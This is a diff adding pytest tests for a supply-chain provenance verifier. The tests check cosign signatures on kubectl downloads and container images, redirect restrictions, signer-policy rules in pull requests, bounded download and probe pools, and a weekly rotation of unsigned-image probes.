+    for name in ("http_proxy", "https_proxy", "HTTP_PROXY", "HTTPS_PROXY", "all_proxy", "ALL_PROXY"):
+        monkeypatch.delenv(name, raising=False)
+    origin, target = redirect
+    origin.location = location.format(port=target.server_port)
+    url = f"http://127.0.0.1:{origin.server_port}/kubectl"
+    with pytest.raises(CheckError) as raised:
+        verify_provenance.fetch(url, tmp_path / "artifact", 10_000, time.monotonic() + 10)
+    assert str(raised.value) == f"{url}: {reason}"
+    assert origin.hits == ["/kubectl"]
+    assert target.hits == []
+    assert not (tmp_path / "artifact").exists()
+
+
+def test_a_redirect_hop_to_the_release_asset_host_is_followed():
+    handler = verify_provenance.AllowedRedirects(KUBECTL)
+    request = urllib.request.Request(KUBECTL)
+    hop = "https://release-assets.githubusercontent.com/asset?sig=x"
+    followed = handler.redirect_request(request, io.BytesIO(), 302, "Found", email.message.Message(), hop)
+    assert followed.full_url == hop
+
+
+@pytest.mark.parametrize(
+    ("error", "reason"),
+    [
+        (urllib.error.HTTPError(KUBECTL + ".sig", 404, "Not Found", {}, None), "HTTPError: HTTP Error 404: Not Found"),
+        (urllib.error.URLError("no route"), "URLError: <urlopen error no route>"),
+        (http.client.RemoteDisconnected("closed"), "RemoteDisconnected: closed"),
+        (http.client.BadStatusLine("x"), "BadStatusLine: x"),
+    ],
+)
+def test_a_signature_file_that_cannot_be_downloaded_names_its_url(kubectl, cosign, served, error, reason):
+    def missing():
+        raise error
+
+    served.routes[KUBECTL + ".sig"] = missing
+    commit(kubectl, {"tools/Dockerfile": KUBECTL_ADD.format(digest=KUBECTL_SHA)})
+    assert pull_request(kubectl) == [f"{KUBECTL}.sig: cannot download: {reason}"]
+    assert cosign.calls() == []
+    assert list(served.temporary.iterdir()) == []
+
+
+def test_a_signed_download_marked_unsigned_in_head_fails_without_a_download(kubectl, cosign, served):
+    head = POLICY_TEXT.replace(BUSYBOX, BUSYBOX + ']\nblob = ["dl.k8s.io/release"')
+    commit(kubectl, {verify_provenance.POLICY: head, "tools/Dockerfile": KUBECTL_ADD.format(digest=KUBECTL_SHA)})
+    assert pull_request(kubectl) == [
+        f"{KUBECTL} sha256:{KUBECTL_SHA}: a signed upstream cannot become unsigned in a pull request; owner bypass"
+    ]
+    assert served.requested == []
+    assert cosign.calls() == []
+
+
+def overlap(intervals):
+    events = sorted([(start, 1) for start, _ in intervals] + [(end, -1) for _, end in intervals])
+    active = peak = 0
+    for _, change in events:
+        active += change
+        peak = max(peak, active)
+    return peak
+
+
+def test_all_runs_image_checks_on_a_bounded_pool_and_reports_in_a_fixed_order(kubectl, cosign, served):
+    digests = [hashlib.sha256(str(number).encode()).hexdigest() for number in range(7)]
+    commit(
+        kubectl,
+        {
+            f"gateway{number}.yaml": f"services:\n  gateway:\n    image: {GATEWAY}:v1.8.{number}@sha256:{digest}\n"
+            for number, digest in enumerate(digests)
+        },
+    )
+    cosign.install({"verify-blob": 0, "verify": 12}, hold=0.3)
+    first = verify_provenance.verify(kubectl, "all", None, 0)
+    assert 1 < overlap([(call["start"], call["end"]) for call in cosign.calls()]) <= verify_provenance.IMAGE_WORKERS
+    pins = sorted(
+        [Pin("image", GATEWAY, "v1.8.1", NODE)]
+        + [Pin("image", GATEWAY, f"v1.8.{number}", digest) for number, digest in enumerate(digests)],
+        key=str,
+    )
+    assert [problem.split(": no signature by ")[0] for problem in first] == [
+        f"{KUBECTL} sha256:{NODE}: downloaded sha256 {KUBECTL_SHA}, pinned {NODE}",
+        *(str(pin) for pin in pins),
+    ]
+    assert verify_provenance.verify(kubectl, "all", None, 0) == first
+
+
+def test_all_runs_downloads_on_a_bounded_pool_and_fetches_each_once(kubectl, cosign, served):
+    files = {}
+    for number in range(5):
+        url = KUBECTL.replace("v1.37.3", f"v1.37.{number + 4}")
+        body = f"kubectl {number}".encode()
+        served.route(url, body, delay=0.1, served=served)
+        served.route(url + ".sig", b"sig")
+        served.route(url + ".cert", b"cert")
+        add = f"ADD --checksum=sha256:{hashlib.sha256(body).hexdigest()} {url} /k{number}\n"
+        files[f"tools{number}/Dockerfile"] = add
+        files[f"again{number}/Dockerfile"] = add
+    commit(kubectl, {"tools/Dockerfile": None, **files})
+    assert verify_provenance.verify(kubectl, "all", None, 0) == []
+    assert 1 < served.peak <= verify_provenance.DOWNLOAD_WORKERS
+    artifacts = [url for url in served.requested if url.endswith("/kubectl")]
+    assert sorted(artifacts) == sorted(set(artifacts)) and len(artifacts) == 5
+
+
+PYTHON = f"python:3.13.18-slim@sha256:{NODE}"
+NOW_SIGNED = f"{PYTHON}: upstream now signs this image; record its signer in {verify_provenance.POLICY}"
+
+
+def weekly(repo, week=0):
+    return verify_provenance.verify(repo, "weekly", None, week)
+
+
+@pytest.mark.parametrize(
+    ("codes", "stderr", "expected"),
+    [
+        ({"regexp": 10}, "", []),
+        ({}, "", [NOW_SIGNED]),
+        (
+            {"regexp": 1},
+            "registry said 500",
+            [f"{PYTHON}: cannot tell whether upstream signs this image: cosign exit 1: registry said 500"],
+        ),
+    ],
+)
+def test_weekly_probes_unsigned_images_and_skips_signed_pins(repository, cosign, codes, stderr, expected):
+    cosign.install(codes, stderr=stderr)
+    assert weekly(repository) == expected
+    assert cosign.argv() == [probe_argv(f"python@sha256:{NODE}")]
+
+
+def test_weekly_reports_pins_with_no_policy_entry(repository, cosign):
+    cosign.install({"regexp": 10})
+    commit(repository, {"tools/Dockerfile": f"FROM node:24.12.0-slim@sha256:{ARBITRARY}\n"})
+    assert weekly(repository) == [
+        f"tools/Dockerfile: node:24.12.0-slim@sha256:{ARBITRARY}: no entry in {verify_provenance.POLICY}"
+    ]
+    assert cosign.argv() == [probe_argv(f"python@sha256:{NODE}")]
+
+
+def test_weekly_never_probes_or_downloads_blobs_or_npm_packages(kubectl, cosign, trusted, monkeypatch):
+    monkeypatch.setattr(verify_provenance, "urlopen", lambda *args, **kwargs: pytest.fail("downloaded"))
+    cosign.install({"regexp": 10})
+    policy = POLICY_TEXT + 'npm = ["left-pad"]\n' + SIGNED_BLOB
+    trusted.write_text(policy)
+    lock = (
+        '{"lockfileVersion": 3, "packages": {"": {}, "node_modules/left-pad": {"version": "1.3.0",'
+        ' "integrity": "sha512-x", "resolved": "https://registry.npmjs.org/left-pad/-/left-pad-1.3.0.tgz"}}}\n'
+    )
+    commit(kubectl, {verify_provenance.POLICY: policy, "web/package-lock.json": lock})
+    assert weekly(kubectl) == []
+    assert cosign.argv() == [probe_argv(f"python@sha256:{NODE}")]
+
+
+def unsigned_pins(count):
+    return [Pin("image", f"library/image{number:02}", "1.0", NODE) for number in range(count)]
+
+
+@pytest.mark.parametrize(
+    ("week", "numbers"),
+    [(0, [0, 1, 2, 3, 4]), (1, [5, 6, 7, 8, 9]), (2, [10, 11, 0, 1, 2]), (3, [3, 4, 5, 6, 7])],
+)
+def test_rotation_probes_a_weekly_slice_that_wraps(week, numbers):
+    pins = unsigned_pins(12)
+    assert verify_provenance.rotation(list(reversed(pins)), week) == [pins[number] for number in numbers]
+
+
+@pytest.mark.parametrize(("names", "start"), [(12, 0), (12, 3), (11, 7), (6, 2), (25, 1)])
+def test_rotation_probes_every_name_within_its_weeks_however_many_digests_each_has(names, start):
+    pins = unsigned_pins(names)
+    pins += [Pin("image", pins[0].name, f"2.{number}", f"{number:064x}") for number in range(9)]
+    pins += [Pin("image", "docker.io/" + pins[1].name, "1.0", f"{number + 100:064x}") for number in range(9)]
+    weeks = -(-names // verify_provenance.PROBES_PER_WEEK)
+    probed = [verify_provenance.rotation(pins, week) for week in range(start, start + weeks)]
+    canonical = [{verify_provenance.canonical_image(pin.name) for pin in week} for week in probed]
+    assert set().union(*canonical) == {verify_provenance.canonical_image(pin.name) for pin in pins}
+    assert all(len(week) == verify_provenance.PROBES_PER_WEEK for week in canonical)
+    assert {pin for week in probed for pin in week} == set(pins)
+
+
+@pytest.mark.parametrize("count", [1, 5])
+def test_rotation_probes_every_image_when_there_are_few(count):
+    pins = unsigned_pins(count)
+    assert verify_provenance.rotation(pins + pins, 7) == pins
+
+
+def test_weekly_probes_only_this_weeks_slice(repository, cosign, trusted):
+    cosign.install({"regexp": 10})
+    names = [f"library/image{number:02}" for number in range(7)]
+    policy = POLICY_TEXT.replace(BUSYBOX, ", ".join([BUSYBOX, *(f'"docker.io/{name}"' for name in names)]))
+    files = {f"images/{name}.Dockerfile": f"FROM {name}:1.0@sha256:{NODE}\n" for name in names}
+    commit(repository, {"Dockerfile": None, verify_provenance.POLICY: policy, **files})
+    trusted.write_text(policy)
+    assert weekly(repository, 1) == []
+    assert sorted(cosign.argv()) == [probe_argv(f"{name}@sha256:{NODE}") for name in [*names[:3], *names[5:]]]
+
+
+def test_main_runs_weekly_with_the_utc_epoch_week(monkeypatch):
+    seen = []
+    monkeypatch.setattr(verify_provenance, "verify", lambda *args: seen.append(args) or [])
+    assert verify_provenance.main(["--mode", "weekly"]) == 0
+    assert seen == [(verify_provenance.ROOT, "weekly", None, (datetime.now(UTC).date() - date(1970, 1, 1)).days // 7)]
